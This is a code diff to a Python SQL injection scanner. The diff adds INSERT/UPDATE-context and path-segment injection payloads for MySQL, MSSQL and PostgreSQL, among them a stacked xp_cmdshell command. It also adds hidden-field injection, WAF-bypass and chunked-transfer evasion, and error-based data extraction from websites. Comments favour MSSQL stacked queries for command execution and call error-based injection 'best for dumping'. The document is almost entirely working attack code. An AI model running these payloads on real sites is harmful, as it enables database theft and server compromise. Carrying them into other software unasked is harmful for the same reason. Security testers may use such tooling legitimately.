@@ -279,6 +279,40 @@ class SQLiScanner:
         ],
     }
     
+    # ═══ v11: INSERT/UPDATE context error-based payloads ═══
+    # Used specifically on forms that likely hit INSERT/UPDATE queries
+    # (registration, profile update, comment, feedback, contact).
+    # These break out of VALUES() or SET clauses instead of WHERE clauses.
+    INSERT_UPDATE_ERROR_PAYLOADS = {
+        "mysql": [
+            # Close VALUES() and inject error extractor
+            "', (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a))-- -",
+            "', EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e)))-- -",
+            "', UPDATEXML(1,CONCAT(0x7e,database(),0x7e),1))-- -",
+            # ON DUPLICATE KEY UPDATE — MySQL-specific INSERT trigger
+            "') ON DUPLICATE KEY UPDATE email=CONCAT(0x7e,version(),0x7e)#",
+            "') ON DUPLICATE KEY UPDATE password=EXTRACTVALUE(1,CONCAT(0x7e,version()))#",
+            # SET context (UPDATE queries)
+            "' WHERE 1=EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -",
+            "' WHERE 1=(SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+        ],
+        "mssql": [
+            # Close VALUES() and stack a conversion error
+            "'); SELECT 1/0-- -",
+            "', CONVERT(int,@@version))-- -",
+            "'); SELECT CONVERT(int,@@version)-- -",
+            "' WHERE 1=CONVERT(int,@@version)-- -",
+            # xp_cmdshell in stacked after INSERT
+            "'); EXEC xp_cmdshell 'whoami'-- -",
+        ],
+        "postgresql": [
+            "', CAST(version() AS int))-- -",
+            "'); SELECT CAST(version() AS int)-- -",
+            "' WHERE 1=CAST(version() AS int)-- -",
+            "' || (SELECT CAST(version() AS int)) || '",
+        ],
+    }
+    
     # Heuristic pre-check payloads
     HEURISTIC_PAYLOADS = [
         "'",
@@ -324,6 +358,17 @@ class SQLiScanner:
         "%bf%27 OR 1=1-- -",
         "%A8%27 OR 1=1-- -",
         "%bf%5c%27 OR 1=1-- -",
+        # ═══ v11: INSERT/UPDATE context payloads ═══
+        # Registration forms, profile updates, comment posts, feedback forms
+        # all use INSERT/UPDATE — standard SELECT-breakout payloads fail there.
+        # These break out of VALUES(...) and INSERT INTO ... SET ... contexts.
+        "', (SELECT version()))-- -",              # INSERT breakout: close value, inject subquery
+        "') ON DUPLICATE KEY UPDATE email=version()#",  # MySQL INSERT on-dup-key
+        "' WHERE 1=1 OR id=",                      # UPDATE WHERE injection
+        "', version())-- -",                        # INSERT trailing column
+        "' + (SELECT @@version) + '",               # MSSQL string concat in INSERT
+        "' || (SELECT version()) || '",             # PostgreSQL concat in INSERT
+        "1); SELECT version()-- -",                 # Stacked after INSERT
     ]
     
     # Time-based payloads
@@ -1291,13 +1336,25 @@ class SQLiScanner:
 
     async def test_post_injection(self, form: Dict, session: aiohttp.ClientSession,
                                    waf_name: Optional[str] = None) -> List[SQLiResult]:
-        """Test POST form parameters for SQL injection."""
+        """Test POST form parameters for SQL injection.
+        v11: Also tests hidden input fields — product_id, category_id, state, etc.
+        are common hidden-field SQLi vectors that were previously skipped."""
         results = []
         action_url = form["action"]
         all_params = {**form["hidden_params"], **form["params"]}
         
-        # Prioritize params by name
-        param_names = list(form["params"].keys())
+        # v11: Merge visible AND hidden params for injection testing.
+        # Hidden fields (product_id, category_id, item_id, state) are prime SQLi targets
+        # because developers assume users can't modify them.
+        param_names = list(form["params"].keys()) + list(form["hidden_params"].keys())
+        # Deduplicate while preserving order (visible params first, then hidden)
+        _seen_params = set()
+        _deduped = []
+        for n in param_names:
+            if n not in _seen_params:
+                _seen_params.add(n)
+                _deduped.append(n)
+        param_names = _deduped
         scored = [(n, self.PARAM_PRIORITY.get(n.lower(), 4)) for n in param_names]
         scored.sort(key=lambda x: x[1], reverse=True)
         ordered_params = [n for n, _ in scored]
@@ -1347,6 +1404,78 @@ class SQLiScanner:
                 except Exception as e:
                     logger.debug(f"POST injection error: {e}")
                     continue
+        
+        # ═══ v11: INSERT/UPDATE context payloads for store-like forms ═══
+        # If standard heuristics didn't hit, try INSERT/UPDATE-specific payloads.
+        # Registration, profile update, comment, feedback forms use INSERT/UPDATE,
+        # not SELECT — standard breakout payloads fail in those contexts.
+        if not results:
+            _store_keywords = re.compile(
+                r"(register|signup|sign.?up|profile|comment|feedback|contact|upload|"
+                r"update|edit|settings|account|subscribe|review|message|post|create|"
+                r"new|add|submit|save|checkout|order|booking|reservation)",
+                re.I,
+            )
+            _is_store_form = bool(
+                _store_keywords.search(action_url) or
+                any(_store_keywords.search(p) for p in all_params.keys())
+            )
+            
+            if _is_store_form:
+                for param_name in ordered_params[:3]:  # Top 3 most promising params
+                    for dbms_key, payloads in self.INSERT_UPDATE_ERROR_PAYLOADS.items():
+                        for payload in payloads[:3]:  # Top 3 payloads per DBMS
+                            try:
+                                test_params = all_params.copy()
+                                test_params[param_name] = str(test_params.get(param_name, "")) + payload
+                                
+                                if waf_name:
+                                    bypasses = self._apply_waf_bypass(payload, waf_name)
+                                    test_params[param_name] = str(all_params.get(param_name, "")) + bypasses[0]
+                                
+                                headers = {"User-Agent": self.user_agent}
+                                
+                                async with self.semaphore:
+                                    if form["method"] == "POST":
+                                        async with session.post(action_url, data=test_params,
+                                                                headers=headers, allow_redirects=True,
+                                                                ssl=False, proxy=self.proxy) as resp:
+                                            body = await resp.text(errors="ignore")
+                                    else:
+                                        test_url = f"{action_url}?{urlencode(test_params)}"
+                                        async with session.get(test_url, headers=headers,
+                                                               allow_redirects=True, ssl=False,
+                                                               proxy=self.proxy) as resp:
+                                            body = await resp.text(errors="ignore")
+                                
+                                dbms = self._detect_dbms(body)
+                                if dbms:
+                                    extracted = self._extract_data(body)
+                                    _result = SQLiResult(
+                                        url=action_url,
+                                        parameter=f"POST:{param_name}",
+                                        vulnerable=True,
+                                        injection_type="error",
+                                        dbms=dbms,
+                                        technique=f"INSERT/UPDATE context ({dbms_key})",
+                                        payload_used=payload,
+                                        confidence=0.85,
+                                        injection_point="post",
+                                        extracted_data=extracted,
+                                    )
+                                    logger.info(
+                                        f"[SQLi][INSERT/UPDATE] {action_url} param={param_name} "
+                                        f"dbms={dbms} context={dbms_key}"
+                                    )
+                                    results.append(_result)
+                                    break  # Got a hit for this param
+                            except Exception as e:
+                                logger.debug(f"INSERT/UPDATE injection error: {e}")
+                                continue
+                        if results:
+                            break  # Already found injection
+                    if results:
+                        break  # Already found injection
         
         return results
 
@@ -2960,11 +3089,24 @@ class SQLiScanner:
                     if not dbms:
                         dbms = likely_dbms[0] if likely_dbms else "mysql"
                     
+                    # v11: DBMS-aware technique ordering.
+                    # MSSQL: stacked queries are the #1 vector (xp_cmdshell, linked servers).
+                    # Others: error > union > boolean > time > stacked (standard priority).
+                    _is_mssql = dbms and dbms.lower() in ("mssql", "microsoft sql server")
+                    
                     # Error-based test (with WAF bypass if needed)
                     error_result = await self.test_error_based(url, param_name, dbms, session)
                     if error_result:
                         results.append(error_result)
                         break  # Error-based = best for dumping, stop immediately
+                    
+                    # v11: For MSSQL, try stacked queries IMMEDIATELY after error-based.
+                    # Stacked queries on MSSQL enable xp_cmdshell, OPENROWSET, etc.
+                    if _is_mssql:
+                        stacked_result = await self.test_stacked_queries(url, param_name, session, dbms_hint=dbms)
+                        if stacked_result:
+                            results.append(stacked_result)
+                            break  # MSSQL stacked = extremely powerful, stop immediately
                     
                     # Union-based test
                     union_result = await self.test_union_based(url, param_name, dbms, session)
@@ -2990,14 +3132,15 @@ class SQLiScanner:
                         # Don't break — keep looking for error/union on other params
                         continue
                     
-                    # Stacked query test (MSSQL/PostgreSQL) — v7.0: pass dbms_hint
-                    stacked_result = await self.test_stacked_queries(url, param_name, session, dbms_hint=dbms)
-                    if stacked_result:
-                        results.append(stacked_result)
-                        if not best_result or best_result.injection_type not in _GOOD_TYPES:
-                            best_result = stacked_result
-                        # Don't break — keep looking for error/union on other params
-                        continue
+                    # Stacked query test (non-MSSQL — PostgreSQL etc.) — v7.0: pass dbms_hint
+                    if not _is_mssql:
+                        stacked_result = await self.test_stacked_queries(url, param_name, session, dbms_hint=dbms)
+                        if stacked_result:
+                            results.append(stacked_result)
+                            if not best_result or best_result.injection_type not in _GOOD_TYPES:
+                                best_result = stacked_result
+                            # Don't break — keep looking for error/union on other params
+                            continue
                     
                     # ORDER BY clause injection (for sort/order params)
                     orderby_result = await self.test_order_by_injection(url, param_name, session)
@@ -3069,9 +3212,15 @@ class SQLiScanner:
                 logger.debug(f"HPP injection test failed: {e}")
 
             # ═══ 9. Chunked Transfer WAF Bypass (v7.0 B.6) ═══
-            if waf_name:
+            # v11: Also try chunked transfer as fallback when NO results found yet,
+            # even without explicit WAF detection — silent/unknown WAFs often block
+            # standard payloads without returning identifiable signatures.
+            _try_chunked = bool(waf_name) or (not results and _has_params)
+            if _try_chunked:
                 try:
-                    chunked_results = await self.test_chunked_transfer_injection(url, session, waf_name)
+                    chunked_results = await self.test_chunked_transfer_injection(
+                        url, session, waf_name or "unknown"
+                    )
                     results.extend(chunked_results)
                 except Exception as e:
                     logger.debug(f"Chunked transfer injection test failed: {e}")
@@ -3091,6 +3240,13 @@ class SQLiScanner:
                     results.extend(second_order_results)
                 except Exception as e:
                     logger.debug(f"Second-order SQLi test failed: {e}")
+
+            # ═══ 12. Path Segment Injection (v11 — REST-style /product/42/details) ═══
+            try:
+                path_seg_results = await self.test_path_segment_injection(url, session, waf_name)
+                results.extend(path_seg_results)
+            except Exception as e:
+                logger.debug(f"Path segment injection test failed: {e}")
         
         except Exception as e:
             logger.error(f"Scan error for {url}: {e}")
@@ -3177,6 +3333,159 @@ class SQLiScanner:
                     "all": jar.cookies,
                 })
         return cookie_list
+
+    # ══════════════════════════ PATH SEGMENT INJECTION (v11) ══════════════════════════
+
+    async def test_path_segment_injection(self, url: str, session: aiohttp.ClientSession,
+                                           waf_name: Optional[str] = None) -> List[SQLiResult]:
+        """Test numeric/short-alpha path segments for SQL injection.
+        
+        REST-style URLs like /product/42/details, /user/123, /category/5/items
+        often embed DB primary keys directly in the path. These are prime SQLi
+        targets because developers rarely sanitize path segments.
+        
+        v11: New vector — previously detected by _score_url_priority (+8 score)
+        but never actually tested.
+        """
+        results = []
+        try:
+            parsed = urlparse(url)
+            path = parsed.path
+            segments = path.split('/')
+            
+            # Find injectable segments: numeric, or short alpha that look like slugs/IDs
+            injectable_indices = []
+            for i, seg in enumerate(segments):
+                if not seg:
+                    continue
+                # Numeric segments (e.g., /42, /123) — most common
+                if seg.isdigit():
+                    injectable_indices.append(i)
+                # Short alphanumeric that could be encoded IDs (e.g., /a3f2, /x9)
+                elif len(seg) <= 8 and re.match(r'^[a-f0-9]+$', seg, re.I) and any(c.isdigit() for c in seg):
+                    injectable_indices.append(i)
+            
+            if not injectable_indices:
+                return results
+            
+            # Quick heuristic payloads for path segments
+            _PATH_PAYLOADS = [
+                ("'", "error"),           # Quote break
+                ("1 OR 1=1", "boolean"),  # Boolean tautology
+                ("1'-- -", "error"),      # Comment termination
+            ]
+            
+            # Full error-based payloads if heuristic hits
+            _PATH_ERROR_PAYLOADS = [
+                "1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)",
+                "1 AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))",
+                "1' AND 1=CONVERT(int,@@version)-- -",
+                "1' AND 1=CAST(version() AS int)-- -",
+            ]
+            
+            dbms_detected = None
+            
+            for idx in injectable_indices:
+                original_seg = segments[idx]
+                
+                # Phase 1: Heuristic test — does the path segment break on a quote?
+                heuristic_hit = False
+                for payload, _ptype in _PATH_PAYLOADS:
+                    test_segments = segments.copy()
+                    if waf_name:
+                        bypasses = self._apply_waf_bypass(payload, waf_name)
+                        test_segments[idx] = bypasses[0] if bypasses else payload
+                    else:
+                        test_segments[idx] = payload
+                    test_url = urlunparse((
+                        parsed.scheme, parsed.netloc, '/'.join(test_segments),
+                        parsed.params, parsed.query, parsed.fragment,
+                    ))
+                    
+                    try:
+                        async with self.semaphore:
+                            async with session.get(
+                                test_url, ssl=False, allow_redirects=True,
+                                proxy=self.proxy,
+                                headers={"User-Agent": self.user_agent},
+                            ) as resp:
+                                body = await resp.text(errors="ignore")
+                        
+                        dbms = self._detect_dbms(body)
+                        if dbms:
+                            heuristic_hit = True
+                            dbms_detected = dbms
+                            break
+                    except Exception:
+                        continue
+                
+                if not heuristic_hit:
+                    continue
+                
+                # Phase 2: Full error-based extraction on confirmed injectable segment
+                for payload in _PATH_ERROR_PAYLOADS:
+                    test_segments = segments.copy()
+                    if waf_name:
+                        bypasses = self._apply_waf_bypass(payload, waf_name)
+                        test_segments[idx] = bypasses[0] if bypasses else payload
+                    else:
+                        test_segments[idx] = payload
+                    test_url = urlunparse((
+                        parsed.scheme, parsed.netloc, '/'.join(test_segments),
+                        parsed.params, parsed.query, parsed.fragment,
+                    ))
+                    
+                    try:
+                        async with self.semaphore:
+                            async with session.get(
+                                test_url, ssl=False, allow_redirects=True,
+                                proxy=self.proxy,
+                                headers={"User-Agent": self.user_agent},
+                            ) as resp:
+                                body = await resp.text(errors="ignore")
+                        
+                        dbms = self._detect_dbms(body)
+                        extracted = self._extract_data(body) if dbms else ""
+                        
+                        if dbms:
+                            results.append(SQLiResult(
+                                url=url,
+                                parameter=f"path_segment[{idx}]={original_seg}",
+                                vulnerable=True,
+                                injection_type="error",
+                                dbms=dbms,
+                                technique="path_segment_error",
+                                confidence=0.90,
+                                injection_point="path",
+                                payload_used=payload,
+                                extracted_data=extracted,
+                            ))
+                            logger.info(
+                                f"[SQLi][PathSeg] Error-based via path segment {idx} "
+                                f"({original_seg}) → {dbms} on {url[:80]}"
+                            )
+                            break  # Got error-based, best type — stop
+                    except Exception:
+                        continue
+                
+                # If error payloads didn't confirm, register the heuristic hit
+                if not any(r.technique == "path_segment_error" for r in results):
+                    results.append(SQLiResult(
+                        url=url,
+                        parameter=f"path_segment[{idx}]={original_seg}",
+                        vulnerable=True,
+                        injection_type="error",
+                        dbms=dbms_detected or "unknown",
+                        technique="path_segment_heuristic",
+                        confidence=0.70,
+                        injection_point="path",
+                        payload_used="'",
+                    ))
+        
+        except Exception as e:
+            logger.debug(f"[PathSeg] Error testing path segments for {url[:60]}: {e}")
+        
+        return results
 
     # ══════════════════════════ SECOND-ORDER SQLi ══════════════════════════
 
